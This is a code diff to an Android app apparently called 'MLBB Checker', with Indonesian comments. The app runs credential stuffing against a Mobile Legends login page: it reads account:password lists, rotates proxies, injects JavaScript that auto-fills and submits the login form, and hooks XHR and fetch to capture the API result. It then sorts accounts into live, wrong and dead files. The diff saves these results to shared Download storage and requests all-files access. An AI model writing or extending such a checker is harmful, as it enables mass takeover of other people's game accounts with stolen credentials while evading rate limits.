@@ -1,7 +1,10 @@
 package com.example.mlbbchecker
 
+import android.content.Intent
 import android.net.Uri
 import android.os.Bundle
+import android.os.Environment
+import android.provider.Settings
 import android.webkit.*
 import android.widget.Toast
 import androidx.activity.ComponentActivity
@@ -31,8 +34,6 @@ class MainActivity : ComponentActivity() {
     private val proxies = mutableListOf<String>()
     private var proxyIndex = 0
     private val proxyLock = Any()
-    
-    // Background thread untuk file I/O (biar nggak nge-lag UI)
     private val ioExecutor = Executors.newSingleThreadExecutor()
     
     private val proxySources = listOf(
@@ -49,8 +50,28 @@ class MainActivity : ComponentActivity() {
         ActivityResultContracts.GetContent()
     ) { uri: Uri? -> if (uri != null) loadFromUri(uri) }
     
+    // ===== FIX: Path ke /sdcard/Download/@@Checker =====
+    private fun getTargetDir(): File {
+        val dir = File(Environment.getExternalStoragePublicDirectory(Environment.DIRECTORY_DOWNLOADS), "@@Checker")
+        if (!dir.exists()) dir.mkdirs()
+        return dir
+    }
+    
     override fun onCreate(b: Bundle?) {
         super.onCreate(b)
+        
+        // Cek izin All Files Access
+        if (!Environment.isExternalStorageManager()) {
+            try {
+                val intent = Intent(Settings.ACTION_MANAGE_APP_ALL_FILES_ACCESS_PERMISSION)
+                intent.data = Uri.parse("package:${packageName}")
+                startActivity(intent)
+            } catch (e: Exception) {
+                val intent = Intent(Settings.ACTION_MANAGE_ALL_FILES_ACCESS_PERMISSION)
+                startActivity(intent)
+            }
+        }
+        
         webView = WebView(this); setContentView(webView)
         webView.settings.apply {
             javaScriptEnabled = true; domStorageEnabled = true
@@ -131,12 +152,10 @@ class MainActivity : ComponentActivity() {
         }
     }
     
-    // ===== FIX: Auto-save setiap 1 akun =====
     private fun saveProgressNow() {
         ioExecutor.execute {
             try {
-                val dir = getExternalFilesDir(null) ?: return@execute
-                // Simpan hasil ke file terpisah
+                val dir = getTargetDir()
                 mapOf(
                     "live.txt" to live,
                     "live_need_email.txt" to liveNeedEmail,
@@ -146,15 +165,9 @@ class MainActivity : ComponentActivity() {
                 ).forEach { (n, l) ->
                     if (l.isNotEmpty()) File(dir, n).writeText(l.joinToString("\n"))
                 }
-                // Simpan progress untuk resume
                 val progress = JSONObject()
                 progress.put("totalAccounts", totalAccounts)
                 progress.put("proxyIndex", proxyIndex)
-                progress.put("live", live.size)
-                progress.put("liveNeedEmail", liveNeedEmail.size)
-                progress.put("wrong", wrong.size)
-                progress.put("die", die.size)
-                progress.put("other", other.size)
                 val queueArr = org.json.JSONArray()
                 queue.forEach { queueArr.put("${it.first}:${it.second}") }
                 progress.put("remainingQueue", queueArr)
@@ -165,7 +178,7 @@ class MainActivity : ComponentActivity() {
     
     private fun loadProgress(): Boolean {
         try {
-            val dir = getExternalFilesDir(null) ?: return false
+            val dir = getTargetDir()
             val f = File(dir, "progress.json")
             if (!f.exists()) return false
             val progress = JSONObject(f.readText())
@@ -222,9 +235,7 @@ class MainActivity : ComponentActivity() {
                 webView.evaluateJavascript("log('[LIVE_NEED_EMAIL] $currentEntry')", null)
                 currentEntry = ""
                 busy = false
-                // Auto-save dulu sebelum reload
                 saveProgressNow()
-                // Reload halaman login
                 webView.evaluateJavascript("log('[RELOAD] Halaman login di-reload...');", null)
                 uiReady = false
                 webView.webViewClient = object : WebViewClient() {
@@ -256,7 +267,6 @@ class MainActivity : ComponentActivity() {
         }
         currentEntry = ""
         busy = false
-        // ===== Auto-save setiap 1 akun selesai =====
         saveProgressNow()
         next()
     }
@@ -265,7 +275,7 @@ class MainActivity : ComponentActivity() {
         proxyFetcher?.cancel(true)
         saveProgressNow()
         webView.evaluateJavascript(
-            "hidePicker();log('=== SELESAI ===');log('LIVE: ${live.size}');log('LIVE_NEED_EMAIL: ${liveNeedEmail.size}');log('WRONG: ${wrong.size}');log('DIE: ${die.size}');log('OTHER: ${other.size}');", 
+            "hidePicker();log('=== SELESAI ===');log('LIVE: ${live.size}');log('LIVE_NEED_EMAIL: ${liveNeedEmail.size}');log('WRONG: ${wrong.size}');log('DIE: ${die.size}');log('OTHER: ${other.size}');log('File disimpan di: /sdcard/Download/@@Checker');", 
             null
         )
     }
@@ -286,21 +296,15 @@ class MainActivity : ComponentActivity() {
         private val JS_INJECT = """
 var currentProxy = null;
 function setProxy(p) { currentProxy = p; log('[PROXY] ' + p); }
-
 function ensureLog(){var b=document.getElementById('mllog');if(!b){b=document.createElement('div');b.id='mllog';b.style='position:fixed;left:0;right:0;bottom:0;max-height:40vh;overflow:auto;background:#000;color:#0f0;font:12px monospace;padding:6px;z-index:999999;';document.body.appendChild(b);}return b;}
 function log(m){var b=ensureLog();var d=document.createElement('div');d.textContent=new Date().toLocaleTimeString()+' '+m;b.appendChild(d);b.scrollTop=b.scrollHeight;}
 function showPicker(){if(document.getElementById('mlpick'))return;var d=document.createElement('div');d.id='mlpick';d.style='position:fixed;top:0;left:0;right:0;bottom:0;background:#111;color:#fff;font:16px monospace;display:flex;flex-direction:column;align-items:center;justify-content:center;z-index:999998;';d.innerHTML='<h2 style=color:#0f0>MLBB Checker</h2><p>Pilih file list.txt</p><button id="btnPick" style="padding:14px 28px;font-size:16px;background:#007bff;color:#fff;border:none;border-radius:8px;margin:8px;">PILIH FILE</button><button id="btnResume" style="padding:14px 28px;font-size:16px;background:#28a745;color:#fff;border:none;border-radius:8px;margin:8px;">RESUME</button><button id="btnPause" style="padding:14px 28px;font-size:16px;background:#ffc107;color:#000;border:none;border-radius:8px;margin:8px;display:none;">PAUSE</button>';document.querySelector('#btnPick').onclick=function(){AndroidBridge.pickFile();};document.querySelector('#btnResume').onclick=function(){AndroidBridge.resumeFromProgress();};document.querySelector('#btnPause').onclick=function(){AndroidBridge.togglePause();};document.body.appendChild(d);}
 function hidePicker(){var p=document.getElementById('mlpick');if(p)p.remove();}
-function showPauseBtn(){var b=document.getElementById('btnPause');if(b)b.style.display='block';}
-
 var XO=XMLHttpRequest.prototype.open,XS=XMLHttpRequest.prototype.send;
 XMLHttpRequest.prototype.open=function(m,u){this.__u=u;return XO.apply(this,arguments);};
 XMLHttpRequest.prototype.send=function(){var s=this;s.addEventListener('load',function(){try{if(String(s.__u).indexOf('accountmtapi')>=0){var d=JSON.parse(s.responseText);log('XHR '+window.__acc+' code='+d.code+' msg='+(d.message||''));AndroidBridge.onResult(JSON.stringify({acc:window.__acc,code:d.code,msg:d.message}));}}catch(e){log('XHR parse err');}});return XS.apply(this,arguments);};
-
 var OF=window.fetch;window.fetch=async function(){var a=arguments;var r=await OF.apply(null,a);try{if(String(a[0]).indexOf('accountmtapi')>=0){var d=await r.clone().json();log('FETCH '+window.__acc+' code='+d.code);AndroidBridge.onResult(JSON.stringify({acc:window.__acc,code:d.code,msg:d.message}));}}catch(e){}return r;};
-
 function setVal(el,v){var d=Object.getOwnPropertyDescriptor(Object.getPrototypeOf(el),'value');d.set.call(el,v);el.dispatchEvent(new Event('input',{bubbles:true}));el.dispatchEvent(new Event('change',{bubbles:true}));}
-
 function doLogin(acc,pwd,t){t=t||0;window.__acc=acc;var ins=[].slice.call(document.querySelectorAll('input'));var p=ins.filter(function(i){return i.type==='password';})[0];var u=ins.filter(function(i){return i.type!=='password';})[0];if(!u||!p){if(t<15){log('no input #'+t);setTimeout(function(){doLogin(acc,pwd,t+1);},400);}else{log('NO INPUT');AndroidBridge.onResult(JSON.stringify({acc:acc,code:-1}));}return;}log('input OK');setVal(u,acc);setVal(p,pwd);var els=[].slice.call(document.querySelectorAll('button,div,span,a'));var btn=null;for(var i=0;i<els.length;i++){if(/login/i.test(els[i].textContent)&&els[i].offsetParent){btn=els[i];break;}}if(btn){log('click login');btn.click();}else if(u.form){log('submit form');u.form.requestSubmit();}else{log('NO BUTTON');AndroidBridge.onResult(JSON.stringify({acc:acc,code:-1}));return;}setTimeout(function(){if(window.__acc===acc){log('TIMEOUT '+acc);AndroidBridge.onResult(JSON.stringify({acc:acc,code:-1}));}},9000);}
 """.trimIndent()
     }
